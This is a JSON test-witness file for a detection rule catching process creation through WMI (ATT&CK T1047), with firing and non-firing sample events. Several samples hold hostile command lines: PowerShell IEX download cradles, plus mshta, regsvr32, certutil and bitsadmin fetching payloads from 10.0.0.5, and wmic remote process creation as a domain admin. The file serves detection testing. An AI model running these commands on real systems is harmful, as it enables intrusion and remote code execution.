@@ -1,0 +1,668 @@
+{
+ "automaton": {
+  "atoms": 6,
+  "classes": 26,
+  "fields": 4,
+  "states": 208,
+  "tests": 26
+ },
+ "automaton_sha256": "d306a8878e760904a22165ada5a0a36ddacc45b63aa98b3485386fbdd40311ab",
+ "digest": "6fe1ab9f025012abd8fd8f074b21b8e2a4cf13c7a359bf08e8f1d3b379e2ea26",
+ "format": 1,
+ "kind": "rule",
+ "rule": "T1047_process_created_through_wmi",
+ "rule_file": "detect/detections/T1047_process_created_through_wmi/rule.yml",
+ "rule_sha256": "03f03ccf248652f70d108a6e1e6316d7363c91d7fc036d5231790b40873d996a",
+ "unicode": "15.1.0",
+ "witnesses": [
+  {
+   "event": {
+    "Image": "\\cmd.exe",
+    "ParentImage": "\\wmiprvse.exe"
+   },
+   "fires": true,
+   "name": "shortest event that fires"
+  },
+  {
+   "event": {
+    "Image": "\\cmd.exe",
+    "ParentImage": "\\wmiprvse.ex"
+   },
+   "fires": false,
+   "name": "nearest event that stays quiet"
+  },
+  {
+   "event": {
+    "CommandLine": "cmd.exe /Q /c whoami /all 1> \\\\127.0.0.1\\ADMIN$\\__1702871234.56 2>&1",
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe"
+   },
+   "fires": true,
+   "name": "behaviour The command interpreter under the provider host #1"
+  },
+  {
+   "event": {
+    "CommandLine": "cmd.exe /c echo rasd_1a2b3c4d > \"C:\\ProgramData\\rasd_1a2b3c4d\\wmi_process_create\\out.txt\"",
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe"
+   },
+   "fires": true,
+   "name": "behaviour The command interpreter under the provider host #2"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -nop -w hidden -c \"IEX (New-Object Net.WebClient).DownloadString('http://10.0.0.5/a')\"",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe"
+   },
+   "fires": true,
+   "name": "behaviour PowerShell under the provider host #1"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe C:\\Users\\Public\\upd.dll,Start",
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe"
+   },
+   "fires": true,
+   "name": "behaviour A script host or a signed proxy binary under the provider host #1"
+  },
+  {
+   "event": {
+    "CommandLine": "mshta.exe http://10.0.0.5/a.hta",
+    "Image": "C:\\Windows\\System32\\mshta.exe",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe"
+   },
+   "fires": true,
+   "name": "behaviour A script host or a signed proxy binary under the provider host #2"
+  },
+  {
+   "event": {
+    "CommandLine": "wmic /node:SRV12 /user:CORP\\da-admin process call create \"cmd.exe /c whoami > C:\\Windows\\Temp\\o.txt\"",
+    "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe"
+   },
+   "fires": true,
+   "name": "behaviour wmic asking WMI to create a process, locally or on another host #1"
+  },
+  {
+   "event": {
+    "CommandLine": "wmic.exe /node:10.0.0.30 path win32_process call create \"C:\\Users\\Public\\svc.exe\"",
+    "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe"
+   },
+   "fires": true,
+   "name": "behaviour wmic asking WMI to create a process, locally or on another host #2"
+  },
+  {
+   "event": {
+    "CommandLine": "whoami.exe /all",
+    "Image": "C:\\Windows\\System32\\whoami.exe",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe"
+   },
+   "fires": false,
+   "name": "behaviour Another program started directly under the provider host #1"
+  },
+  {
+   "event": {
+    "CommandLine": "C:\\Windows\\Temp\\agent.exe -connect 10.0.0.5",
+    "Image": "C:\\Windows\\Temp\\agent.exe",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe"
+   },
+   "fires": false,
+   "name": "behaviour Another program started directly under the provider host #2"
+  },
+  {
+   "event": {
+    "CommandLine": "cmd.exe /c echo rasd_1a2b3c4d > \"C:\\ProgramData\\rasd_1a2b3c4d\\wmi_process_create\\out.txt\"",
+    "Computer": "LAB-WS01.lab.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "OriginalFileName": "Cmd.Exe",
+    "ParentCommandLine": "C:\\Windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "LAB\\labuser",
+    "_case": "red: wmi_process_create emulation"
+   },
+   "fires": true,
+   "name": "true_positive #1"
+  },
+  {
+   "event": {
+    "CommandLine": "cmd.exe /Q /c whoami /all 1> \\\\127.0.0.1\\ADMIN$\\__1702871234.56 2>&1",
+    "Computer": "SRV12.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "OriginalFileName": "Cmd.Exe",
+    "ParentCommandLine": "C:\\Windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "Impacket wmiexec shell writing its output to ADMIN$"
+   },
+   "fires": true,
+   "name": "true_positive #2"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -nop -w hidden -c \"IEX (New-Object Net.WebClient).DownloadString('http://10.0.0.5/a')\"",
+    "Computer": "SRV12.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentCommandLine": "C:\\Windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "wmic /node process call create starting PowerShell on the target"
+   },
+   "fires": true,
+   "name": "true_positive #3"
+  },
+  {
+   "event": {
+    "CommandLine": "pwsh.exe -c Get-Process",
+    "Computer": "SRV12.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+    "OriginalFileName": "pwsh.dll",
+    "ParentCommandLine": "C:\\Windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "PowerShell 7 started over WMI"
+   },
+   "fires": true,
+   "name": "true_positive #4"
+  },
+  {
+   "event": {
+    "CommandLine": "cscript.exe //nologo C:\\Windows\\Temp\\p.vbs",
+    "Computer": "SRV12.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\cscript.exe",
+    "OriginalFileName": "cscript.exe",
+    "ParentCommandLine": "C:\\Windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "Script host running a dropped script over WMI"
+   },
+   "fires": true,
+   "name": "true_positive #5"
+  },
+  {
+   "event": {
+    "CommandLine": "wscript.exe C:\\Users\\Public\\run.js",
+    "Computer": "SRV12.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\wscript.exe",
+    "OriginalFileName": "wscript.exe",
+    "ParentCommandLine": "C:\\Windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "wscript started over WMI"
+   },
+   "fires": true,
+   "name": "true_positive #6"
+  },
+  {
+   "event": {
+    "CommandLine": "mshta.exe http://10.0.0.5/a.hta",
+    "Computer": "SRV12.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\mshta.exe",
+    "OriginalFileName": "MSHTA.EXE",
+    "ParentCommandLine": "C:\\Windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "mshta fetching a remote application over WMI"
+   },
+   "fires": true,
+   "name": "true_positive #7"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe C:\\Users\\Public\\upd.dll,Start",
+    "Computer": "SRV12.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentCommandLine": "C:\\Windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "rundll32 loading a dropped library over WMI"
+   },
+   "fires": true,
+   "name": "true_positive #8"
+  },
+  {
+   "event": {
+    "CommandLine": "regsvr32.exe /s /n /u /i:http://10.0.0.5/a.sct scrobj.dll",
+    "Computer": "SRV12.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\regsvr32.exe",
+    "OriginalFileName": "REGSVR32.EXE",
+    "ParentCommandLine": "C:\\Windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "regsvr32 scriptlet over WMI"
+   },
+   "fires": true,
+   "name": "true_positive #9"
+  },
+  {
+   "event": {
+    "CommandLine": "certutil.exe -urlcache -f http://10.0.0.5/a.exe C:\\Windows\\Temp\\a.exe",
+    "Computer": "SRV12.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\certutil.exe",
+    "OriginalFileName": "CertUtil.exe",
+    "ParentCommandLine": "C:\\Windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "certutil download over WMI"
+   },
+   "fires": true,
+   "name": "true_positive #10"
+  },
+  {
+   "event": {
+    "CommandLine": "bitsadmin.exe /transfer j http://10.0.0.5/a.exe C:\\Windows\\Temp\\a.exe",
+    "Computer": "SRV12.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+    "OriginalFileName": "bitsadmin.exe",
+    "ParentCommandLine": "C:\\Windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "bitsadmin transfer over WMI"
+   },
+   "fires": true,
+   "name": "true_positive #11"
+  },
+  {
+   "event": {
+    "CommandLine": "svch.exe /c ipconfig /all",
+    "Computer": "SRV12.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\Temp\\svch.exe",
+    "OriginalFileName": "Cmd.Exe",
+    "ParentCommandLine": "C:\\Windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "cmd.exe copied and renamed, read by its PE name"
+   },
+   "fires": true,
+   "name": "true_positive #12"
+  },
+  {
+   "event": {
+    "CommandLine": "cmd.exe /c hostname",
+    "Computer": "SRV12.corp.local",
+    "EventID": 4688,
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "Security 4688 of cmd.exe under WmiPrvSE.exe (no PE name in that event)"
+   },
+   "fires": true,
+   "name": "true_positive #13"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -c hostname",
+    "Computer": "SRV12.corp.local",
+    "EventID": 4688,
+    "Image": "C:\\Windows\\System32\\powershell.exe",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "Security 4688 of powershell.exe under WmiPrvSE.exe (no PE name in that event)"
+   },
+   "fires": true,
+   "name": "true_positive #14"
+  },
+  {
+   "event": {
+    "CommandLine": "pwsh.exe -c hostname",
+    "Computer": "SRV12.corp.local",
+    "EventID": 4688,
+    "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "Security 4688 of pwsh.exe under WmiPrvSE.exe (no PE name in that event)"
+   },
+   "fires": true,
+   "name": "true_positive #15"
+  },
+  {
+   "event": {
+    "CommandLine": "wscript.exe C:\\Windows\\Temp\\a.vbs",
+    "Computer": "SRV12.corp.local",
+    "EventID": 4688,
+    "Image": "C:\\Windows\\System32\\wscript.exe",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "Security 4688 of wscript.exe under WmiPrvSE.exe (no PE name in that event)"
+   },
+   "fires": true,
+   "name": "true_positive #16"
+  },
+  {
+   "event": {
+    "CommandLine": "cscript.exe C:\\Windows\\Temp\\a.vbs",
+    "Computer": "SRV12.corp.local",
+    "EventID": 4688,
+    "Image": "C:\\Windows\\System32\\cscript.exe",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "Security 4688 of cscript.exe under WmiPrvSE.exe (no PE name in that event)"
+   },
+   "fires": true,
+   "name": "true_positive #17"
+  },
+  {
+   "event": {
+    "CommandLine": "mshta.exe C:\\Windows\\Temp\\a.hta",
+    "Computer": "SRV12.corp.local",
+    "EventID": 4688,
+    "Image": "C:\\Windows\\System32\\mshta.exe",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "Security 4688 of mshta.exe under WmiPrvSE.exe (no PE name in that event)"
+   },
+   "fires": true,
+   "name": "true_positive #18"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe C:\\Windows\\Temp\\a.dll,Run",
+    "Computer": "SRV12.corp.local",
+    "EventID": 4688,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "Security 4688 of rundll32.exe under WmiPrvSE.exe (no PE name in that event)"
+   },
+   "fires": true,
+   "name": "true_positive #19"
+  },
+  {
+   "event": {
+    "CommandLine": "regsvr32.exe /s C:\\Windows\\Temp\\a.dll",
+    "Computer": "SRV12.corp.local",
+    "EventID": 4688,
+    "Image": "C:\\Windows\\System32\\regsvr32.exe",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "Security 4688 of regsvr32.exe under WmiPrvSE.exe (no PE name in that event)"
+   },
+   "fires": true,
+   "name": "true_positive #20"
+  },
+  {
+   "event": {
+    "CommandLine": "certutil.exe -decode C:\\Windows\\Temp\\a.b64 C:\\Windows\\Temp\\a.exe",
+    "Computer": "SRV12.corp.local",
+    "EventID": 4688,
+    "Image": "C:\\Windows\\System32\\certutil.exe",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "Security 4688 of certutil.exe under WmiPrvSE.exe (no PE name in that event)"
+   },
+   "fires": true,
+   "name": "true_positive #21"
+  },
+  {
+   "event": {
+    "CommandLine": "bitsadmin.exe /list",
+    "Computer": "SRV12.corp.local",
+    "EventID": 4688,
+    "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "Security 4688 of bitsadmin.exe under WmiPrvSE.exe (no PE name in that event)"
+   },
+   "fires": true,
+   "name": "true_positive #22"
+  },
+  {
+   "event": {
+    "CommandLine": "wmic /node:SRV12 /user:CORP\\da-admin process call create \"cmd.exe /c whoami > C:\\Windows\\Temp\\o.txt\"",
+    "Computer": "WS17.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+    "OriginalFileName": "wmic.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "User": "CORP\\da-admin",
+    "_case": "wmic creating a process on another host with /node"
+   },
+   "fires": true,
+   "name": "true_positive #23"
+  },
+  {
+   "event": {
+    "CommandLine": "wmic  process call create notepad.exe",
+    "Computer": "WS17.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+    "OriginalFileName": "wmic.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "User": "CORP\\da-admin",
+    "_case": "wmic creating a local process (public T1047 recording)"
+   },
+   "fires": true,
+   "name": "true_positive #24"
+  },
+  {
+   "event": {
+    "CommandLine": "wmic.exe /node:10.0.0.30 path win32_process call create \"C:\\Users\\Public\\svc.exe\"",
+    "Computer": "WS17.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+    "OriginalFileName": "wmic.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "User": "CORP\\da-admin",
+    "_case": "wmic through the class path"
+   },
+   "fires": true,
+   "name": "true_positive #25"
+  },
+  {
+   "event": {
+    "CommandLine": "wmic process call create calc.exe",
+    "Computer": "WS17.corp.local",
+    "EventID": 1,
+    "Image": "C:\\ProgramData\\w.exe",
+    "OriginalFileName": "wmic.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "User": "CORP\\da-admin",
+    "_case": "wmic copied and renamed, read by its PE name"
+   },
+   "fires": true,
+   "name": "true_positive #26"
+  },
+  {
+   "event": {
+    "CommandLine": "wmic  process call create calc.exe",
+    "Computer": "WS17.corp.local",
+    "EventID": 4688,
+    "Image": "C:\\Windows\\SysWOW64\\wbem\\WMIC.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "User": "CORP\\da-admin",
+    "_case": "Security 4688 of wmic creating a process (no PE name in that event)"
+   },
+   "fires": true,
+   "name": "true_positive #27"
+  },
+  {
+   "event": {
+    "CommandLine": "C:\\Windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding",
+    "Computer": "SRV12.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "OriginalFileName": "Wmiprvse.exe",
+    "ParentCommandLine": "C:\\Windows\\system32\\svchost.exe -k DcomLaunch -p",
+    "ParentImage": "C:\\Windows\\System32\\svchost.exe",
+    "User": "NT AUTHORITY\\NETWORK SERVICE",
+    "_case": "WMI provider host restarting itself"
+   },
+   "fires": false,
+   "name": "true_negative #1"
+  },
+  {
+   "event": {
+    "CommandLine": "C:\\Windows\\system32\\WerFault.exe -u -p 4412 -s 512",
+    "Computer": "SRV12.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WerFault.exe",
+    "OriginalFileName": "WerFault.exe",
+    "ParentCommandLine": "C:\\Windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "NT AUTHORITY\\SYSTEM",
+    "_case": "Error reporting for a crashed provider"
+   },
+   "fires": false,
+   "name": "true_negative #2"
+  },
+  {
+   "event": {
+    "CommandLine": "msiexec.exe /i C:\\Packages\\agent.msi /qn",
+    "Computer": "SRV12.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\msiexec.exe",
+    "OriginalFileName": "msiexec.exe",
+    "ParentCommandLine": "C:\\Windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "NT AUTHORITY\\SYSTEM",
+    "_case": "msiexec started by a WMI product install"
+   },
+   "fires": false,
+   "name": "true_negative #3"
+  },
+  {
+   "event": {
+    "CommandLine": "cmd.exe",
+    "Computer": "WS17.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "OriginalFileName": "Cmd.Exe",
+    "ParentCommandLine": "C:\\Windows\\Explorer.EXE",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "User": "CORP\\jdoe",
+    "_case": "cmd.exe started by explorer"
+   },
+   "fires": false,
+   "name": "true_negative #4"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -File C:\\Scripts\\inventory.ps1",
+    "Computer": "SRV12.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "ParentCommandLine": "C:\\Windows\\system32\\svchost.exe -k netsvcs -p -s Schedule",
+    "ParentImage": "C:\\Windows\\System32\\svchost.exe",
+    "User": "NT AUTHORITY\\SYSTEM",
+    "_case": "PowerShell started by a scheduled task host"
+   },
+   "fires": false,
+   "name": "true_negative #5"
+  },
+  {
+   "event": {
+    "CommandLine": "cmd.exe /c echo",
+    "Computer": "WS17.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "OriginalFileName": "Cmd.Exe",
+    "ParentCommandLine": "C:\\Tools\\WmiPrvSE.exe.bak\\launcher.exe",
+    "ParentImage": "C:\\Tools\\WmiPrvSE.exe.bak\\launcher.exe",
+    "User": "CORP\\jdoe",
+    "_case": "A tool named like the provider host in another folder starting cmd"
+   },
+   "fires": false,
+   "name": "true_negative #6"
+  },
+  {
+   "event": {
+    "CommandLine": "notepad.exe C:\\Windows\\Temp\\a.txt",
+    "Computer": "SRV12.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\notepad.exe",
+    "OriginalFileName": "NOTEPAD.EXE",
+    "ParentCommandLine": "C:\\Windows\\system32\\wbem\\wmiprvse.exe -secured -Embedding",
+    "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+    "User": "CORP\\da-admin",
+    "_case": "Notepad started over WMI (a program the rule does not name)"
+   },
+   "fires": false,
+   "name": "true_negative #7"
+  },
+  {
+   "event": {
+    "CommandLine": "wmic process list brief",
+    "Computer": "WS17.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+    "OriginalFileName": "wmic.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "User": "CORP\\da-admin",
+    "_case": "wmic listing processes"
+   },
+   "fires": false,
+   "name": "true_negative #8"
+  },
+  {
+   "event": {
+    "CommandLine": "wmic process where name=\"notepad.exe\" call terminate",
+    "Computer": "WS17.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+    "OriginalFileName": "wmic.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "User": "CORP\\da-admin",
+    "_case": "wmic ending a hung process"
+   },
+   "fires": false,
+   "name": "true_negative #9"
+  },
+  {
+   "event": {
+    "CommandLine": "wmic shadowcopy call create Volume=C:\\",
+    "Computer": "WS17.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+    "OriginalFileName": "wmic.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "User": "CORP\\da-admin",
+    "_case": "wmic creating a shadow copy"
+   },
+   "fires": false,
+   "name": "true_negative #10"
+  },
+  {
+   "event": {
+    "CommandLine": "cmd.exe /c echo wmic process call create is blocked by policy >> C:\\Logs\\note.txt",
+    "Computer": "WS17.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "OriginalFileName": "Cmd.Exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "User": "CORP\\da-admin",
+    "_case": "cmd writing a note about wmic process call create"
+   },
+   "fires": false,
+   "name": "true_negative #11"
+  },
+  {
+   "event": {
+    "CommandLine": "wmic /output:C:\\Temp\\created-processes.txt process list brief",
+    "Computer": "WS17.corp.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+    "OriginalFileName": "wmic.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "User": "CORP\\it-admin",
+    "_case": "wmic writing a process list to a file named for created processes"
+   },
+   "fires": false,
+   "name": "true_negative #12"
+  }
+ ]
+}
